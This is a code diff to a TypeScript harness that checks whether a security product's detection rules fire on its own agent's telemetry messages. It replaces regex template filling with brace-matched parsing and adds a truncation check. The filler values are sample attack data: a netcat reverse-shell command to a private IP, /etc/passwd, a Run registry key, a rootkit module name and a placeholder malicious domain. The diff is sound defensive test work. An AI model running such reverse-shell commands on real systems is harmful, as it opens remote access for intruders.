@@ -26,20 +26,96 @@ import { join } from "path";
 
 const AGENT_DIR = join(process.cwd(), "agent");
 
-/** Realistic fillers so an interpolated template becomes a plausible event. */
+/**
+ * Choose a realistic value for one `${...}` expression, keyed on what the
+ * expression MENTIONS. Substitutions are ordered most-specific first: `targetComm`
+ * contains "comm", and `raddr` contains "addr", so a loose earlier rule would
+ * swallow them.
+ */
+function fillerFor(expr: string): string {
+  const e = expr.toLowerCase();
+  // A ternary whose branches are literal text is not a value slot — it is prose
+  // the message really does emit. Prefer the truthy branch so the interesting
+  // half of the message survives (" (possible defense evasion / agent tamper)"),
+  // because that is the half a rule would key on.
+  const tern = /^[^?]*\?\s*(['"`])((?:(?!\1)[\s\S])*)\1\s*:/.exec(expr);
+  if (tern) return tern[2];
+  if (/sig(nal)?name|\bsigname\b/.test(e)) return "SIGKILL";
+  if (/targetcomm/.test(e)) return "falcon-sensor";
+  if (/\bcomm\b|\bexe\b|\bimage\b|\bprocess\b|\bbin\b|\bproc\b/.test(e)) return "/usr/bin/nc";
+  if (/\bcmd\b|command|cmdline/.test(e)) return "nc -e /bin/bash 10.0.0.5 4444";
+  if (/\bkey\b|registry|reg_/.test(e)) return "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run";
+  if (/module|\bmod\b/.test(e)) return "rootkit_lkm";
+  if (/path|\bfile\b|mount/.test(e)) return "/etc/passwd";
+  if (/\bhash\b|sha\d*|md5/.test(e)) return "9b74c9897bac770ffc029102a200c5de2a3d4e5f60718293a4b5c6d7e8f90112";
+  if (/domain|\bdns\b|query|fqdn/.test(e)) return "evil.example.test";
+  if (/raddr|laddr|\baddr\b|\bip\b/.test(e)) return "203.0.113.7";
+  if (/rport|lport|port/.test(e)) return "4444";
+  if (/\buid\b|user|account|owner/.test(e)) return "root";
+  if (/host|node|agent(name|id)?/.test(e)) return "web01";
+  if (/\bpid\b|target/.test(e)) return "1337";
+  if (/\bcode\b|\bn\b|count|total|cap/.test(e)) return "3";
+  return "x";
+}
+
+/**
+ * Expand a template literal's `${...}` slots, brace-matching rather than
+ * regex-matching.
+ *
+ * WHY NOT A REGEX. The previous `\$\{[^}]*\}` stopped at the FIRST `}`, so a
+ * nested slot like `${cmd ? ` — ${clip(cmd, 200)}` : ""}` was cut in half and
+ * the remainder left as literal `: ""}` inside the message. Combined with the
+ * extractor truncating at the `"` inside `${comm || "pid " + pid}`, every one of
+ * the fifteen kernel-telemetry messages was tested as a fragment ending in
+ * `${comm || ` — a string no rule could ever match. The tool then reported 14 of
+ * 15 as uncovered. That is a harness artifact presented as a product gap, which
+ * is worse than no report at all.
+ */
 function fill(t: string): string {
-  return t
-    .replace(/\$\{[^}]*path[^}]*\}/gi, "/etc/passwd")
-    .replace(/\$\{[^}]*file[^}]*\}/gi, "/etc/passwd")
-    .replace(/\$\{[^}]*(cmd|command)[^}]*\}/gi, "nc -e /bin/bash 10.0.0.5 4444")
-    .replace(/\$\{[^}]*(user|account)[^}]*\}/gi, "root")
-    .replace(/\$\{[^}]*(host|node)[^}]*\}/gi, "web01")
-    .replace(/\$\{[^}]*(ip|addr)[^}]*\}/gi, "203.0.113.7")
-    .replace(/\$\{[^}]*(port)[^}]*\}/gi, "4444")
-    .replace(/\$\{[^}]*(proc|image|bin)[^}]*\}/gi, "/usr/bin/nc")
-    .replace(/\$\{[^}]*(domain|dns|query)[^}]*\}/gi, "evil.example.test")
-    .replace(/\$\{[^}]*(hash|sha)[^}]*\}/gi, "9b74c9897bac770ffc029102a200c5de2a3d4e5f60718293a4b5c6d7e8f90112")
-    .replace(/\$\{[^}]*\}/g, "x");
+  let out = "";
+  for (let i = 0; i < t.length; ) {
+    const start = t.indexOf("${", i);
+    if (start < 0) { out += t.slice(i); break; }
+    out += t.slice(i, start);
+    let depth = 0, j = start + 1;
+    for (; j < t.length; j++) {
+      const c = t[j];
+      if (c === "`" || c === '"' || c === "'") { j = skipString(t, j); continue; }
+      if (c === "{") depth++;
+      else if (c === "}") { depth--; if (depth === 0) break; }
+    }
+    if (j >= t.length) { out += t.slice(start); break; } // unbalanced — leave as-is
+    out += fillerFor(fill(t.slice(start + 2, j))); // inner slots first
+    i = j + 1;
+  }
+  return out;
+}
+
+/** Index of the closing quote for the string literal starting at `i`. */
+function skipString(s: string, i: number): number {
+  const q = s[i];
+  for (let j = i + 1; j < s.length; j++) {
+    if (s[j] === "\\") { j++; continue; }
+    if (s[j] === "$" && q === "`" && s[j + 1] === "{") { // nested template slot
+      let d = 0;
+      for (j = j + 1; j < s.length; j++) {
+        if (s[j] === "{") d++;
+        else if (s[j] === "}") { d--; if (d === 0) break; }
+      }
+      continue;
+    }
+    if (s[j] === q) return j;
+  }
+  return s.length;
+}
+
+/**
+ * Read one string/template literal starting at `i` (which must be its opening
+ * quote) and return the raw contents plus the index just past the close.
+ */
+function readLiteral(src: string, i: number): { body: string; end: number } {
+  const close = skipString(src, i);
+  return { body: src.slice(i + 1, close), end: close + 1 };
 }
 
 /** Message templates, read out of the agent source rather than hand-written. */
@@ -48,8 +124,12 @@ function templates(): Array<{ module: string; text: string }> {
   for (const f of readdirSync(AGENT_DIR).filter((n) => n.startsWith("exsiem-") && n.endsWith(".js"))) {
     const src = readFileSync(join(AGENT_DIR, f), "utf8");
     const seen = new Set<string>();
-    for (const m of src.matchAll(/message:\s*[`"]([^`"\n]{12,200})[`"]/g)) {
-      const t = fill(m[1]);
+    for (const m of src.matchAll(/message:\s*(?=[`"'])/g)) {
+      const q = m.index! + m[0].length;
+      const { body } = readLiteral(src, q);
+      if (body.length < 12 || body.length > 400) continue;
+      const t = fill(body).replace(/\s+/g, " ").trim();
+      if (t.length < 12) continue;
       if (seen.has(t.slice(0, 60))) continue;
       seen.add(t.slice(0, 60));
       out.push({ module: f.replace(/\.js$/, ""), text: t });
@@ -80,10 +160,25 @@ async function main(): Promise<void> {
 
   const tmpl = templates();
 
+  // ── Control 2: the extracted messages must be WHOLE ──────────────────────
+  // A truncated template is a string no rule can match, and it lands in the
+  // report as a gap. The first version of this tool cut every message at the
+  // quote inside `${comm || "pid " + pid}` and duly reported 14 of 15 kernel
+  // messages uncovered — an artifact of its own extractor. Any residue of an
+  // unexpanded expression means the reader is wrong; say so instead of counting
+  // it.
+  const malformed = tmpl.filter((t) => /\$\{|\|\|\s*$|\?\s*$|`/.test(t.text));
+  if (malformed.length > 0) {
+    console.log(`❌ ${malformed.length} extracted message(s) are truncated or still hold an unexpanded expression.`);
+    for (const m of malformed.slice(0, 8)) console.log(`   ${m.module}: ${m.text.slice(0, 110)}`);
+    console.log("   Refusing to report coverage: these can never match, and would be filed as gaps.");
+    process.exit(1);
+  }
+
   console.log("\n═══════════════════════════════════════════════════════════════");
   console.log("  Does any rule fire on OUR OWN agent's telemetry?");
   console.log("═══════════════════════════════════════════════════════════════");
-  console.log(`  message templates : ${tmpl.length} (extracted from agent/ source)`);
+  console.log(`  message templates : ${tmpl.length} (extracted from agent/ source, all fully expanded)`);
 
   const byModule = new Map<string, { total: number; covered: number; uncovered: string[] }>();
   for (const t of tmpl) {
@@ -109,13 +204,23 @@ async function main(): Promise<void> {
     console.log(`  ${mod.padEnd(26)} ${String(e.covered).padStart(2)}/${e.total} templates matched${flag}`);
   }
 
+  const totalTemplates = rows.reduce((n, [, e]) => n + e.total, 0);
+  const totalUncovered = rows.reduce((n, [, e]) => n + e.uncovered.length, 0);
+
   console.log("\n───────────────────────────────────────────────────────────────");
   console.log(`  modules whose telemetry triggers NOTHING: ${silentModules} of ${rows.length}`);
+  console.log(`  individual messages no rule reacts to  : ${totalUncovered} of ${totalTemplates}`);
   console.log("───────────────────────────────────────────────────────────────");
+
+  // Every uncovered message, not just those from all-zero modules. A module
+  // scoring 1/15 is not "covered" — it has fourteen blind spots, and the earlier
+  // module-level view hid them behind a non-zero count. The per-message list is
+  // the actionable unit: each line is one thing the agent can see and no rule
+  // reacts to.
   for (const [mod, e] of rows) {
-    if (e.covered !== 0) continue;
-    console.log(`\n  · ${mod}`);
-    for (const u of e.uncovered.slice(0, 3)) console.log(`      ${u}`);
+    if (e.uncovered.length === 0) continue;
+    console.log(`\n  · ${mod}  (${e.uncovered.length} of ${e.total} uncovered)`);
+    for (const u of e.uncovered) console.log(`      ${u}`);
   }
   console.log("\n  A zero is a CANDIDATE, not a proven gap: some modules feed asset");
   console.log("  inventory or UEBA rather than a rule, and a rule may key on the");
